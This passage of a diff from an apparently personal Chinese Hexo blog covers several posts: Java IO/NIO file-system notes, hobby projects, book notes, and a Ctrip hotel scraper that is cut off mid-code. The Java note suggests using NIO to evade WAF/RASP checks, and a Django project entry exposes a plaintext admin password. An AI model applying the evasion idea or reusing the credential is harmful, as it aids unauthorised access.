-<h2 id="JAVA-IO-文件系统"><a href="#JAVA-IO-文件系统" class="headerlink" title="JAVA IO 文件系统"></a>JAVA IO 文件系统</h2><p>Java抽象出了一个文件系统的对象:<code>java.io.FileSystem</code>，不同的操作系统有不一样的文件系统,例如<code>Windows</code>和<code>Unix</code>就是两种不一样的文件系统： <code>java.io.UnixFileSystem</code>、<code>java.io.WinNTFileSystem</code><br><img src="https://tuchuang-1300339532.cos.ap-chengdu.myqcloud.com/img/20210707110434.png" alt="img"><br><code>java.io.FileSystem</code>是一个抽象类，它抽象了对文件的操作，不同操作系统版本的JDK会实现其抽象的方法从而也就实现了跨平台的文件的访问操作。</p>
-<p>需要注意的点有：<br>\1. 并不是所有的文件操作都在<code>java.io.FileSystem</code>中定义,文件的读取最终调用的是<code>java.io.FileInputStream#read0、readBytes</code>、<code>java.io.RandomAccessFile#read0、readBytes</code>,而写文件调用的是<code>java.io.FileOutputStream#writeBytes</code>、<code>java.io.RandomAccessFile#write0</code>。<br>\2. Java有两类文件系统API！一个是基于<code>阻塞模式的IO</code>的文件系统，另一是JDK7+基于<code>NIO.2</code>的文件系统。</p>
-<h3 id="FileInputStream"><a href="#FileInputStream" class="headerlink" title="FileInputStream#"></a>FileInputStream<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/#fileinputstream">#</a></h3><p>示例代码如下。</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.ByteArrayOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileInputStream;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line"><span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line"><span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\Users\11624\Desktop\test.txt&quot;</span>);</span><br><span class="line"><span class="type">FileInputStream</span> <span class="variable">fileInputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileInputStream</span>(file);</span><br><span class="line"><span class="type">int</span> <span class="variable">a</span> <span class="operator">=</span> <span class="number">0</span>;</span><br><span class="line"><span class="type">byte</span>[] bytes = <span class="keyword">new</span> <span class="title class_">byte</span>[<span class="number">1024</span>];</span><br><span class="line"><span class="type">ByteArrayOutputStream</span> <span class="variable">byteArrayOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">ByteArrayOutputStream</span>();</span><br><span class="line"><span class="keyword">while</span> ((a = fileInputStream.read(bytes)) != -<span class="number">1</span>) &#123;java</span><br><span class="line">byteArrayOutputStream.write(bytes, <span class="number">0</span>, a);</span><br><span class="line">&#125;</span><br><span class="line">System.out.println(byteArrayOutputStream.toString());</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<h3 id="FileOutputStream"><a href="#FileOutputStream" class="headerlink" title="FileOutputStream"></a>FileOutputStream</h3><p>示例代码如下。</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.nio.charset.StandardCharsets;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line">        <span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\\Users\\11624\\Desktop\\test2.txt&quot;</span>);</span><br><span class="line">        <span class="type">String</span> <span class="variable">content</span> <span class="operator">=</span> <span class="string">&quot;Hello world.&quot;</span>;</span><br><span class="line">        <span class="type">FileOutputStream</span> <span class="variable">fileOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileOutputStream</span>(file);</span><br><span class="line">        fileOutputStream.write(content.getBytes(StandardCharsets.UTF_8));</span><br><span class="line">        fileOutputStream.flush();</span><br><span class="line">        fileOutputStream.close();</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-
-
-
-<h2 id="JAVA-NIO-2-文件系统"><a href="#JAVA-NIO-2-文件系统" class="headerlink" title="JAVA NIO.2 文件系统#"></a>JAVA NIO.2 文件系统<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/#java-nio2-%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F">#</a></h2><p>Java 7提出了一个基于NIO的文件系统，这个NIO文件系统和阻塞IO文件系统两者是完全独立的。<code>java.nio.file.spi.FileSystemProvider</code>对文件的封装和<code>java.io.FileSystem</code>同理。<br>NIO的文件操作在不同的系统的最终实现类也是不一样的，比如Mac的实现类是: <code>sun.nio.fs.UnixNativeDispatcher</code>,而Windows的实现类是<code>sun.nio.fs.WindowsNativeDispatcher</code>。<br>合理的利用NIO文件系统这一特性我们可以绕过某些只是防御了<code>java.io.FileSystem</code>的<code>WAF</code>&#x2F;<code>RASP</code></p>
-]]></content>
-      <categories>
-        <category>网络安全</category>
-      </categories>
-      <tags>
-        <tag>JAVA文件系统</tag>
       </tags>
   </entry>
   <entry>
@@ -481,26 +501,6 @@
       </categories>
       <tags>
         <tag>Redis漏洞利用</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>hexo报错</title>
-    <url>/2025/07/11/hexo%E6%8A%A5%E9%94%99/</url>
-    <content><![CDATA[<h1 id="hexo报错"><a href="#hexo报错" class="headerlink" title="hexo报错"></a>hexo报错</h1><p>报错信息：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111823344.png"></p>
-<p>提示是push有问题，找到git的目录，git bash here</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111825569.png"></p>
-<p>再pull,push就没问题了</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111828227.png"></p>
-<p>接下来就</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">hexo clean</span><br><span class="line">hexo g</span><br><span class="line">hexo d</span><br></pre></td></tr></table></figure>
-
-]]></content>
-      <categories>
-        <category>其他</category>
-      </categories>
-      <tags>
-        <tag>hexo报错</tag>
       </tags>
   </entry>
   <entry>
@@ -713,6 +713,71 @@
       </tags>
   </entry>
   <entry>
+    <title>stm32_88点阵式_俄罗斯方块</title>
+    <url>/2025/07/11/stm32_88%E7%82%B9%E9%98%B5%E5%BC%8F_%E4%BF%84%E7%BD%97%E6%96%AF%E6%96%B9%E5%9D%97/</url>
+    <content><![CDATA[<h1 id="stm32-88点阵式-俄罗斯方块（附源码）"><a href="#stm32-88点阵式-俄罗斯方块（附源码）" class="headerlink" title="stm32_88点阵式_俄罗斯方块（附源码）"></a>stm32_88点阵式_俄罗斯方块（附源码）</h1><p>用的b站江科大套件</p>
+<p>这个点阵式焊反了，需要自己改</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015945.png"></p>
+<p>整体</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015916.png"></p>
+<p>游戏时：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018733.png"></p>
+<p>游戏结束会滚动显示end 和游戏分数</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018347.png"></p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112019650.png"></p>
+<p>项目地址：<br><a href="https://github.com/hanggerui88/stm32_game">https://github.com/hanggerui88/stm32_game</a></p>
+]]></content>
+      <categories>
+        <category>课设</category>
+      </categories>
+      <tags>
+        <tag>stm32_88点阵式_俄罗斯方块</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>习思想</title>
+    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
+    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
+<blockquote>
+<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
+</blockquote>
+]]></content>
+      <categories>
+        <category>考公</category>
+      </categories>
+      <tags>
+        <tag>习思想</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>django·blog</title>
+    <url>/2025/07/11/sinead%C2%B7django%C2%B7blog/</url>
+    <content><![CDATA[<h1 id="django·blog（附源码）"><a href="#django·blog（附源码）" class="headerlink" title="django·blog（附源码）"></a>django·blog（附源码）</h1><p>登陆</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857894.png"></p>
+<p>注册</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857016.png"></p>
+<p>未登录时主页：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857626.png"></p>
+<p>登陆之后</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857713.png"></p>
+<p>归档页面，可以根据标签筛选和排序</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858608.png"></p>
+<p>详情页</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858348.png"></p>
+<p>账号&#x2F;密码：admin&#x2F;Zxd040404</p>
+<p>在这里改数据库配置：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111902242.png"></p>
+<p>项目地址：</p>
+<p><a href="https://github.com/hanggerui88/myblog/tree/master">https://github.com/hanggerui88/myblog/tree/master</a></p>
+]]></content>
+      <categories>
+        <category>课设</category>
+      </categories>
+      <tags>
+        <tag>django·blog</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>ssrf-ctfhub</title>
     <url>/2024/04/25/ssrf-ctfhub/</url>
     <content><![CDATA[<h1 id="ssrf-ctfhub"><a href="#ssrf-ctfhub" class="headerlink" title="ssrf-ctfhub"></a>ssrf-ctfhub</h1><h2 id="什么是-SSRF"><a href="#什么是-SSRF" class="headerlink" title="什么是 SSRF?"></a>什么是 SSRF?</h2><p>攻击者从外网通过 SSRF 攻击访问到内网，接着对内网的应用展开攻击，这些应用包括但不限于 MySQL，redis，SMTP 等等 ……</p>
@@ -871,83 +936,6 @@
       </tags>
   </entry>
   <entry>
-    <title>django·blog</title>
-    <url>/2025/07/11/sinead%C2%B7django%C2%B7blog/</url>
-    <content><![CDATA[<h1 id="django·blog（附源码）"><a href="#django·blog（附源码）" class="headerlink" title="django·blog（附源码）"></a>django·blog（附源码）</h1><p>登陆</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857894.png"></p>
-<p>注册</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857016.png"></p>
-<p>未登录时主页：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857626.png"></p>
-<p>登陆之后</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111857713.png"></p>
-<p>归档页面，可以根据标签筛选和排序</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858608.png"></p>
-<p>详情页</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111858348.png"></p>
-<p>账号&#x2F;密码：admin&#x2F;Zxd040404</p>
-<p>在这里改数据库配置：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111902242.png"></p>
-<p>项目地址：</p>
-<p><a href="https://github.com/hanggerui88/myblog/tree/master">https://github.com/hanggerui88/myblog/tree/master</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>django·blog</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>习思想</title>
-    <url>/2025/10/05/%E4%B9%A0%E6%80%9D%E6%83%B3/</url>
-    <content><![CDATA[<h1 id="习思想"><a href="#习思想" class="headerlink" title="习思想"></a>习思想</h1><p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510052124899.png"></p>
-<blockquote>
-<p>差不多就做到这吧，还有二十大部分没有细看，还有一些细节没有补充🐫</p>
-</blockquote>
-]]></content>
-      <categories>
-        <category>考公</category>
-      </categories>
-      <tags>
-        <tag>习思想</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>stm32_88点阵式_俄罗斯方块</title>
-    <url>/2025/07/11/stm32_88%E7%82%B9%E9%98%B5%E5%BC%8F_%E4%BF%84%E7%BD%97%E6%96%AF%E6%96%B9%E5%9D%97/</url>
-    <content><![CDATA[<h1 id="stm32-88点阵式-俄罗斯方块（附源码）"><a href="#stm32-88点阵式-俄罗斯方块（附源码）" class="headerlink" title="stm32_88点阵式_俄罗斯方块（附源码）"></a>stm32_88点阵式_俄罗斯方块（附源码）</h1><p>用的b站江科大套件</p>
-<p>这个点阵式焊反了，需要自己改</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015945.png"></p>
-<p>整体</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015916.png"></p>
-<p>游戏时：</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018733.png"></p>
-<p>游戏结束会滚动显示end 和游戏分数</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018347.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112019650.png"></p>
-<p>项目地址：<br><a href="https://github.com/hanggerui88/stm32_game">https://github.com/hanggerui88/stm32_game</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>stm32_88点阵式_俄罗斯方块</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>人生目标1.0</title>
-    <url>/2026/12/10/%E4%BA%BA%E7%94%9F%E7%9B%AE%E6%A0%871.0/</url>
-    <content><![CDATA[<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/main/20261210123836.png"></p>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>人生目标</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>住宿登记辅助系统</title>
     <url>/2025/07/11/%E4%BD%8F%E5%AE%BF%E7%99%BB%E8%AE%B0%E8%BE%85%E5%8A%A9%E7%B3%BB%E7%BB%9F/</url>
     <content><![CDATA[<h1 id="住宿登记辅助系统-（附源码）"><a href="#住宿登记辅助系统-（附源码）" class="headerlink" title="住宿登记辅助系统 （附源码）"></a>住宿登记辅助系统 （附源码）</h1><p>设计了触发器，动态获得未来14天的房间状态以及房价，</p>
@@ -963,6 +951,18 @@
       </categories>
       <tags>
         <tag>java</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>人生目标1.0</title>
+    <url>/2026/12/10/%E4%BA%BA%E7%94%9F%E7%9B%AE%E6%A0%871.0/</url>
+    <content><![CDATA[<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/main/20261210123836.png"></p>
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>人生目标</tag>
       </tags>
   </entry>
   <entry>
@@ -1117,6 +1117,107 @@
       </tags>
   </entry>
   <entry>
+    <title>思考快与慢</title>
+    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
+    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
+<li>两个概念：</li>
+</ol>
+<ul>
+<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
+<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
+</ul>
+<ol start="2">
+<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
+</li>
+<li><p>系统1：</p>
+</li>
+</ol>
+<ul>
+<li><p>快思考，无意识，即时触发</p>
+</li>
+<li><p>视觉错觉</p>
+</li>
+<li><p>记忆错觉</p>
+<ul>
+<li>反复想某个事情，大脑以为真实发生过</li>
+<li>情绪强烈时候会窄化注意力，细节偏差</li>
+<li>被后续信息”改写“原始记忆</li>
+</ul>
+</li>
+<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
+</li>
+<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
+</li>
+<li><p>启发法：</p>
+<table>
+<thead>
+<tr>
+<th align="left">代表性启发法</th>
+<th>根据事物与典型原型的相似度快速判断其归属</th>
+<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
+<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">可得性启发法</td>
+<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
+<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
+<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
+</tr>
+</tbody></table>
+</li>
+<li><p>因果性直觉：大脑自动把片段连成故事</p>
+</li>
+<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
+</li>
+</ul>
+<ol start="4">
+<li>系统2：</li>
+</ol>
+<ul>
+<li>心流模式就是进入系统2模式</li>
+<li>紧张的时候更多使用系统2</li>
+</ul>
+<ol start="5">
+<li>系统1和系统2：</li>
+</ol>
+<ul>
+<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
+<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
+<li>系统1存数据，系统2检索分析</li>
+<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
+</ul>
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>思考快与慢</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>携程酒店数据爬虫笔记</title>
+    <url>/2025/07/11/%E6%90%BA%E7%A8%8B%E9%85%92%E5%BA%97%E6%95%B0%E6%8D%AE%E7%88%AC%E8%99%AB/</url>
+    <content><![CDATA[<h1 id="携程酒店数据爬虫笔记（附源码）"><a href="#携程酒店数据爬虫笔记（附源码）" class="headerlink" title="携程酒店数据爬虫笔记（附源码）"></a>携程酒店数据爬虫笔记（附源码）</h1><h2 id="项目概述"><a href="#项目概述" class="headerlink" title="项目概述"></a>项目概述</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line">dp = ChromiumPage() <span class="comment"># 启动无头浏览器</span></span><br><span class="line"></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>) <span class="comment"># 监听指定API请求</span></span><br></pre></td></tr></table></figure>
+
+
+
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">packet = dp.listen.wait() <span class="comment"># 等待目标API响应</span></span><br><span class="line"></span><br><span class="line">json_data = packet.response.body <span class="comment"># 获取原始JSON</span></span><br><span class="line"></span><br><span class="line">hotel_list_data = json_data[<span class="string">&#x27;data&#x27;</span>][<span class="string">&#x27;hotelList&#x27;</span>] <span class="comment"># 提取酒店列表</span></span><br></pre></td></tr></table></figure>
+
+<p>代码：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> DrissionPage._pages.chromium_page <span class="keyword">import</span> ChromiumPage</span><br><span class="line"></span><br><span class="line">f = <span class="built_in">open</span>(<span class="string">&#x27;../database/data4.csv&#x27;</span>, mode=<span class="string">&#x27;w&#x27;</span>, encoding=<span class="string">&#x27;utf-8&#x27;</span>, newline=<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">csv_writer = csv.DictWriter(f, fieldnames=[</span><br><span class="line">    <span class="string">&#x27;酒店&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;酒店图片&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;房间类型&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评论&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;价格&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;区域&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评分&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评价&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;环境&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;卫生&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;服务&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;设施&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;标签&#x27;</span>,</span><br><span class="line">])</span><br><span class="line">csv_writer.writeheader()</span><br><span class="line"><span class="comment"># 打开浏览器</span></span><br><span class="line">dp = ChromiumPage()</span><br><span class="line"><span class="comment"># 监听数据包</span></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>)</span><br><span class="line"><span class="comment"># 访问网站</span></span><br><span class="line">dp.get(<span class="string">&#x27;https://hotels.ctrip.com/hotels/list?countryId=1&amp;city=159&amp;provinceId=0&amp;checkin=2025/07/10&amp;checkout=2025/07/17&amp;optionId=159&amp;optionType=City&amp;directSearch=0&amp;display=%E5%90%89%E6%9E%97%E5%B8%82&amp;crn=1&amp;adult=2&amp;children=0&amp;searchBoxArg=t&amp;travelPurpose=0&amp;ctm_ref=ix_sb_dl&amp;domestic=1&amp;&amp;highPrice=400&amp;barCurr=CNY&amp;hotPoi=50%7C50%7C55502325&amp;sort=9&amp;lowPrice=300&amp;priceQuickFilters=4&#x27;</span>)</span><br><span class="line">    <span class="comment"># 等待并获取数据包</span></span><br><span class="line">packet = dp.listen.wait()</span><br><span class="line"><span class="comment"># 获取JSON数据</span></span><br><span class="line">json_data = packet.response.body</span><br><span class="line"><span class="comment"># 提取酒店列表</span></span><br><span class="line">hotel_list_data = json_data[<span class="string">&#x27;data&#x27;</span>][<span class="string">&#x27;hotelList&#x27;</span>]</span><br><span class="line"></span><br><span class="line">hotel_list = []</span><br><span class="line"></span><br><span class="line"><span class="comment"># 遍历每个酒店数据</span></span><br><span class="line"><span class="keyword">for</span> hotel_data <span class="keyword">in</span> hotel_list_data:</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        <span class="comment"># 获取酒店信息块</span></span><br><span class="line">        hotel_info = hotel_data[<span class="string">&#x27;hotelInfo&#x27;</span>]</span><br><span class="line">        position_info = hotel_info[<span class="string">&#x27;positionInfo&#x27;</span>]</span><br><span class="line">        comment_info = hotel_info.get(<span class="string">&#x27;commentInfo&#x27;</span>, &#123;&#125;)</span><br><span class="line"></span><br><span class="line">        room_type = <span class="string">&quot;未知&quot;</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理房间信息（取第一个房型）</span></span><br><span class="line">        room_info = &#123;&#125;</span><br><span class="line">        <span class="keyword">if</span> hotel_data.get(<span class="string">&#x27;roomInfo&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(hotel_data[<span class="string">&#x27;roomInfo&#x27;</span>]) &gt; <span class="number">0</span>:</span><br><span class="line">            room_info = hotel_data[<span class="string">&#x27;roomInfo&#x27;</span>][<span class="number">0</span>]</span><br><span class="line">            room_summary = room_info.get(<span class="string">&#x27;summary&#x27;</span>, &#123;&#125;)</span><br><span class="line">            room_type = room_summary.get(<span class="string">&#x27;saleRoomName&#x27;</span>, <span class="string">&#x27;未知&#x27;</span>)</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理用户评论</span></span><br><span class="line">        comment_title = <span class="string">&quot;&quot;</span></span><br><span class="line">        <span class="keyword">if</span> comment_info.get(<span class="string">&#x27;oneSentenceComment&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(comment_info[<span class="string">&#x27;oneSentenceComment&#x27;</span>]) &gt; <span class="number">0</span>:</span><br><span class="line">            comment_title = comment_info[<span class="string">&#x27;oneSentenceComment&#x27;</span>][<span class="number">0</span>].get(<span class="string">&#x27;tagTitle&#x27;</span>, <span class="string">&#x27;&#x27;</span>)</span><br><span class="line">        hotel_id = hotel_info[<span class="string">&#x27;summary&#x27;</span>][<span class="string">&#x27;hotelId&#x27;</span>]</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 提取酒店图片</span></span><br><span class="line">        image_urls = []</span><br><span class="line">        <span class="keyword">if</span> <span class="string">&#x27;hotelImages&#x27;</span> <span class="keyword">in</span> hotel_info <span class="keyword">and</span> <span class="string">&#x27;multiImgs&#x27;</span> <span class="keyword">in</span> hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>]:</span><br><span class="line">            <span class="keyword">for</span> img <span class="keyword">in</span> hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>][<span class="string">&#x27;multiImgs&#x27;</span>]:</span><br><span class="line">                image_urls.append(img[<span class="string">&#x27;url&#x27;</span>])</span><br><span class="line">        <span class="comment"># 拼接图片为逗号分隔的字符串</span></span><br><span class="line">        image_str = <span class="string">&quot;, &quot;</span>.join(image_urls)</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理各分项评分</span></span><br><span class="line">        sub_scores = comment_info.get(<span class="string">&#x27;subScore&#x27;</span>, [])</span><br><span class="line">        environment = sub_scores[<span class="number">0</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">0</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        health = sub_scores[<span class="number">1</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">1</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        service = sub_scores[<span class="number">2</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">2</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        facilities = sub_scores[<span class="number">3</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">3</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 收集标签</span></span><br><span class="line">        tag_list = []</span><br><span class="line">        <span class="keyword">for</span> room <span class="keyword">in</span> hotel_data.get(<span class="string">&#x27;roomInfo&#x27;</span>, []):</span><br><span class="line">            <span class="keyword">for</span> tag_type <span class="keyword">in</span> [<span class="string">&#x27;advantageTags&#x27;</span>, <span class="string">&#x27;promotionTags&#x27;</span>, <span class="string">&#x27;discountTags&#x27;</span>]:</span><br><span class="line">                <span class="keyword">if</span> room.get(<span class="string">&#x27;roomTags&#x27;</span>) <span class="keyword">and</span> tag_type <span class="keyword">in</span> room[<span class="string">&#x27;roomTags&#x27;</span>]:</span><br><span class="line">                    <span class="keyword">for</span> tag <span class="keyword">in</span> room[<span class="string">&#x27;roomTags&#x27;</span>][tag_type]:</span><br><span class="line">                        tag_list.append(tag.get(<span class="string">&#x27;tagTitle&#x27;</span>, <span class="string">&#x27;&#x27;</span>))</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 构建数据字典</span></span><br><span class="line">        dit = &#123;</span><br><span class="line">            <span class="string">&#x27;酒店&#x27;</span>: hotel_info[<span class="string">&#x27;nameInfo&#x27;</span>][<span class="string">&#x27;name&#x27;</span>],</span><br><span class="line">            <span class="string">&#x27;酒店图片&#x27;</span>:hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>][<span class="string">&#x27;multiImgs&#x27;</span>][<span class="number">0</span>][<span class="string">&#x27;url&#x27;</span>],</span><br><span class="line">            <span class="string">&#x27;房间类型&#x27;</span>:room_type,</span><br><span class="line">            <span class="string">&#x27;评论&#x27;</span>: comment_title,</span><br><span class="line">            <span class="string">&#x27;价格&#x27;</span>: room_info.get(<span class="string">&#x27;priceInfo&#x27;</span>, &#123;&#125;).get(<span class="string">&#x27;price&#x27;</span>, <span class="string">&#x27;无&#x27;</span>) <span class="keyword">if</span> room_info <span class="keyword">else</span> <span class="string">&#x27;无&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;区域&#x27;</span>: position_info[<span class="string">&#x27;zoneNames&#x27;</span>][<span class="number">0</span>] <span class="keyword">if</span> position_info.get(<span class="string">&#x27;zoneNames&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(</span><br><span class="line">                position_info[<span class="string">&#x27;zoneNames&#x27;</span>]) &gt; <span 